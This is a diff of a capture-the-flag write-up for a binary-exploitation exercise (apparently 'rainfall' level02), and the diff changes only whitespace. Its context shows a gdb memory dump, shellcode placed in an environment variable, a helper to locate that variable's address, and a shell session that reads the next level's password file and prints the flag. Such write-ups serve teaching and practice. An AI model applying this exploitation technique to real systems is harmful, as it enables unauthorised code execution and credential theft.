@@ -74,6 +74,7 @@ some of the data:
 0x7fffffffdfe0:	0x00007fffffffe042	0x000000000040157a
 0x7fffffffdff0:	0x0000006569786964
 ```
+
 The buffer, that was originally filled with `41` characters now contains trash from the `dump_records()` function
 
 However, the first 4 bytes are untouched. This does not leave enough space to store a shellcode, so we decided to use an environnement variable to store the shellcode, and to make the RSP register point to it.
@@ -103,6 +104,7 @@ int main(int argc, char **argv) {
     exit(0);
 }
 ```
+
 We can use this small script to figure out the address of the env var outside of gdb:
 ```shell
 level02@rainfall:~$ ./dixit S
@@ -125,7 +127,6 @@ whoami
 flag02
 cat /home/flag02/.pass
 qeplvibynup98phqb312dkvhtpdkklac
-
-
 ```
+
 Success !! we've got the flag
